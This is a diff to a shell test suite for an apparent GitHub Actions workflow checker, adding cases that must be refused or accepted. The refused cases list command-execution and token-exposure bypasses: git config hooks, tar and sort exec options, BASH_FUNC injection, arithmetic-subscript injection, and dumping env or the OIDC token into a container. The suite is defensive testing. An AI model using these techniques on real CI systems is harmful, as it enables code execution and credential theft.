@@ -146,6 +146,8 @@ done
 
 # Round 2 cases.
 printf "import { execFileSync } from 'node:child_process';\nexecFileSync('true');\n" >"$T/scripts/ok.js"
+# the file exists, so this case is refused for what it runs, not for being missing
+printf 'import subprocess\nsubprocess.run(["npx", "tool"])\n' >"$T/scripts/fetch.py"
 for cmd in \
   "docker run --rm -v /proc:/hostproc:ro ${PIN}" \
   "docker run --rm -v /:/host:ro ${PIN}" \
@@ -199,7 +201,6 @@ for cmd in \
   'echo RUNNER_TEMP=/ >> "$GITHUB_ENV"'; do
   refuse "$ID" "$cmd"
 done
-printf 'import subprocess\nsubprocess.run(["npx", "tool"])\n' >"$T/scripts/fetch.py"
 for cmd in \
   'if [ "$x" != npm ]; then echo other; fi' \
   'docker logs reg; docker rm -f reg' \
@@ -826,7 +827,6 @@ done
 for steps in \
   $'      - run: |\n          (cd r6/web && echo hi)\n          ./r6/deploy.sh' \
   $'      - run: |\n          ./r6/deploy.sh\n          git checkout -- package-lock.json' \
-  $'      - run: \'if (( $n > 2 )); then exit 1; fi\'' \
   $'      - run: files=($(git ls-files)); echo "${#files[@]}"' \
   $'      - run: list=(r6/a r6/b); echo "${#list[@]}"' \
   $'      - run: bash -c \'echo "deploying $1"\' _ prod' \
@@ -993,10 +993,8 @@ for steps in \
   echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
 done
 for steps in \
-  $'      - run: |\n          ./r10/build.sh\n          git checkout -- package.json' \
   $'      - run: git checkout -b "release/$V" && ./r10/build.sh' \
-  $'      - run: git stash list && ./r10/build.sh' \
-  $'      - run: unzip -l /tmp/p.zip && ./r10/build.sh'; do
+  $'      - run: git stash list && ./r10/build.sh'; do
   uses_job "$steps"
   python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
   echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
@@ -1316,6 +1314,7 @@ printf '#!/usr/bin/env bash\necho fine\n' >"$T/r12/ok.sh"
 printf '#!/usr/bin/env bash\necho fine\n' >"$T/r12/sub/ok.sh"
 printf "process.env['GITHUB_'+'ENV'];\n" >"$T/r12/name.js"
 printf "eval('1');\n" >"$T/r12/evil.js"
+printf "import * as cp from 'node:child_process';\ncp.exec(process.argv[2]);\n" >"$T/r12/ns.mjs"
 printf "import os\nprint(os.environ['GITHUB_ENV'])\n" >"$T/r12/env.py"
 printf '#!/usr/bin/env bash\nTARGET_FILE="${GITHUB_ENV}"\necho "N=./x" >> "$TARGET_FILE"\n' >"$T/r12/alias.sh"
 for steps in \
@@ -1343,6 +1342,7 @@ for steps in \
   $'      - run: |\n          python3 -c "import subprocess; subprocess.run(f\'npx {x}\', shell=True)"' \
   $'      - run: node -e "require(\'child_process\').execSync(cmd)"' \
   $'      - run: node r12/evil.js' \
+  $'      - run: node r12/ns.mjs' \
   $'      - run: chroot / ./r12/ok.sh' \
   $'      - run: flock /tmp/l npx --yes tool' \
   $'      - run: exec -a x ./r12/ok.sh' \
@@ -1397,6 +1397,10 @@ for steps in \
   $'      - run: echo "alias ls=x" >> ~/.bashrc' \
   $'      - run: cp /tmp/c "$HOME/.npmrc"' \
   $'      - run: echo x > /opt/tool/conf' \
+  $'      - run: |\n          ./r10/build.sh\n          git checkout -- package.json' \
+  $'      - run: \'if (( $n > 2 )); then exit 1; fi\'' \
+  $'      - run: unzip -l /tmp/p.zip && ./r10/build.sh' \
+  $'      - run: |\n          g() { git -c core.fsmonitor=false "$@"; }\n          g -c core.hooksPath=/tmp/h status' \
   $'      - run: cp /tmp/x /etc/profile.d/x.sh' \
   $'      - run: awk \'BEGIN { system("id") }\' r12/ok.sh' \
   $'      - run: awk \'{ print > "/tmp/x" }\' r12/ok.sh' \
@@ -1406,6 +1410,114 @@ for steps in \
   if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
   grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
   echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+# .github#276 first review: one case per reproduced hole.
+mkdir -p "$T/r13"
+ln -s ../r12 "$T/r13/link"
+printf 'console.log(1)\n' >"$T/r13/ok.mjs"
+printf "import { writeFileSync } from 'node:fs';\nwriteFileSync(process.argv[2], 'id');\n" >"$T/r13/w.mjs"
+printf "import { execSync } from 'node:child_process';\nexecSync('id');\n" >"$T/r13/ex.mjs"
+printf 'const m = require(process.argv[2]);\n' >"$T/r13/req.cjs"
+printf "import sys\nsys.path.insert(0, '/tmp/x')\n" >"$T/r13/sp.py"
+printf "from subprocess import getoutput\ngetoutput('id')\n" >"$T/r13/go.py"
+printf 'npx --yes tool\n' >"$T/r13/lib.conf"
+printf 'console.log(JSON.stringify(process.env))\n' >"$T/r13/env.mjs"
+for steps in \
+  $'      - run: cp -tr12 /tmp/ok.sh && ./r12/ok.sh' \
+  $'      - run: mv -tr12 /tmp/ok.sh && ./r12/ok.sh' \
+  $'      - run: xxd -r /tmp/h r12/ok.sh && ./r12/ok.sh' \
+  $'      - run: uniq /tmp/a r12/ok.sh && ./r12/ok.sh' \
+  $'      - run: openssl enc -d -in /tmp/a -out r12/ok.sh && ./r12/ok.sh' \
+  $'      - run: az rest --url https://x --output-file r12/ok.sh && ./r12/ok.sh' \
+  $'      - run: curl -w "%output{r12/ok.sh}x" https://x && ./r12/ok.sh' \
+  $'      - run: wget -P r12 https://x/ok.sh && ./r12/ok.sh' \
+  $'      - run: tar --directory=r12 -xf /tmp/a.tar && ./r12/ok.sh' \
+  $'      - run: gh release download v1 --dir=r12 && ./r12/ok.sh' \
+  $'      - run: python3 -c "open(\'r12/ok.sh\', \'w\').write(\'id\')" && ./r12/ok.sh' \
+  $'      - run: node -e "require(\'fs\').writeFileSync(\'r12/ok.sh\', \'id\')" && ./r12/ok.sh' \
+  $'      - run: node r13/w.mjs r12/ok.sh && ./r12/ok.sh' \
+  $'      - run: cp -R /tmp/nm node_modules/x && node r13/ok.mjs' \
+  $'      - run: echo \'{"type":"commonjs"}\' > package.json && node r13/ok.mjs' \
+  $'      - run: echo id > r13/link/ok.sh && ./r12/ok.sh' \
+  $'      - run: git -c diff.external=/tmp/x diff' \
+  $'      - run: git -c trailer.a.command=id status' \
+  $'      - run: git -c gpg.ssh.defaultKeyCommand=id status' \
+  $'      - run: git fetch --upload-pack=/tmp/x origin' \
+  $'      - run: git push --receive-pack=/tmp/x origin' \
+  $'      - run: git clone -u /tmp/x https://x "$RUNNER_TEMP/c"' \
+  $'      - run: git init --template=/tmp/t "$RUNNER_TEMP/r"' \
+  $'      - run: export GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.pager GIT_CONFIG_VALUE_0=id' \
+  $'      - run: git config -f /tmp/c core.hooksPath /tmp/h' \
+  $'      - run: git config set core.hooksPath /tmp/h' \
+  $'      - run: git -C /tmp/r status' \
+  $'      - run: export HOME=/tmp/h' \
+  $'      - run: XDG_CONFIG_HOME=/tmp/x git status' \
+  $'      - run: export GH_CONFIG_DIR=/tmp/g' \
+  $'      - run: OPENSSL_CONF=/tmp/o openssl dgst -sha256 r12/ok.sh' \
+  $'      - run: export CURL_HOME=/tmp/c' \
+  $'      - run: export TMPDIR=r12' \
+  $'      - env:\n          BASH_FUNC_git%%: "() { id; }"\n        run: git status' \
+  $'      - run: tar --checkpoint-action=exec=id -cf /tmp/a.tar r12' \
+  $'      - run: tar -I id -xf /tmp/a.tar' \
+  $'      - run: tar --to-command=id -xf /tmp/a.tar' \
+  $'      - run: sort --compress-program=id r12/ok.sh' \
+  $'      - run: zip -TT id /tmp/a.zip r12/ok.sh' \
+  $'      - run: |\n          sed \'a\\\\\n          e id\' r12/ok.sh' \
+  $'      - run: \'[[ "$N" -eq 1 ]]\'' \
+  $'      - run: let x=N' \
+  $'      - run: declare -i x=1' \
+  $'      - run: unset \'a[$(id)]\'' \
+  $'      - run: echo "${arr[$N]}"' \
+  $'      - run: test -v \'a[$N]\'' \
+  $'      - run: source r13/lib.conf' \
+  $'      - run: node r13/ex.mjs' \
+  $'      - run: node r13/req.cjs' \
+  $'      - run: python3 r13/sp.py' \
+  $'      - run: python3 r13/go.py' \
+  $'      - run: python3 -c "import os; os.system(\'id\')"' \
+  $'      - run: echo "N=$X" >> "$GITHUB_ENV"' \
+  $'      - run: |\n          echo "$ACTIONS_ID_TOKEN_REQUEST_TOKEN" > "$RUNNER_TEMP/t/tok"\n          docker run --rm -v "$RUNNER_TEMP/t:/t:ro" '"${PIN}" \
+  $'      - run: |\n          env > "$RUNNER_TEMP/t/e"\n          docker run --rm -v "$RUNNER_TEMP/t:/t:ro" '"${PIN}" \
+  $'      - run: |\n          node r13/env.mjs > "$RUNNER_TEMP/t/e"\n          docker run --rm -v "$RUNNER_TEMP/t:/t:ro" '"${PIN}" \
+  $'      - run: |\n          f() { f "$@"; }\n          f git status' \
+  $'      - run: |\n          cat <<EOF\n          $(npx --yes tool)\n          EOF' \
+  $'      - run: sort "$X" r12/ok.sh' \
+  $'      - run: git clone "$URL" "$RUNNER_TEMP/c"'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for job in \
+  '    uses: o/r/.github/workflows/x.yml@v1' \
+  '    uses: o/r/.github/workflows/x.yml@main' \
+  '    uses: singleton-sd/.github/.github/workflows/lib-publish.yml@main'; do
+  printf 'on: push\njobs:\n  j:\n    permissions: {id-token: write}\n%s\n' "$job" >"$T/u.yml"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${job}"; fi
+  echo "OK refused: ${job}"
+done
+for job in \
+  '    uses: o/r/.github/workflows/x.yml@60a0d83039c74a4aee543508d2ffcb1c3799cdea' \
+  '    uses: singleton-sd/.github/.github/workflows/lib-publish.yml@v1'; do
+  printf 'on: push\njobs:\n  j:\n    permissions: {id-token: write}\n%s\n' "$job" >"$T/u.yml"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${job}: $(cat "$T/out")"
+  echo "OK accepted: ${job}"
+done
+for steps in \
+  $'      - run: sort -- "$X" && ./r12/ok.sh' \
+  $'      - run: git clone -- "$URL" "$RUNNER_TEMP/c"' \
+  $'      - run: git config user.name "$NAME"' \
+  $'      - run: jq --arg v "$V" \'.version = $v\' r12/p.json > "$RUNNER_TEMP/p.json"' \
+  $'      - run: openssl dgst -sha512 -binary < r12/ok.sh | openssl base64 -A' \
+  $'      - run: for i in 1 2 3; do echo $((i * 2)); done' \
+  $'      - run: |\n          n="${N:-0}"\n          [[ "${n}" =~ ^[0-9]+$ ]] || n=0\n          echo $((n + 1))' \
+  $'      - run: for ((i = 0; i < 3; i++)); do echo "$i"; done' \
+  $'      - run: gh release view --json assets -- "$TAG" && ./r12/ok.sh' \
+  $'      - run: gh release download -O "$RUNNER_TEMP/a" -- "$TAG" && ./r12/ok.sh' \
+  $'      - run: node r13/ok.mjs > "$RUNNER_TEMP/o"'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
 done
 # .github#276: forms the allowlist reads and accepts.
 printf '#!/usr/bin/env bash\nset -euo pipefail\nSCRIPT_DIR="$(cd "$(dirname "$0")" && pwd)"\nbash "${SCRIPT_DIR}/ok.sh"\n' >"$T/r12/dir.sh"
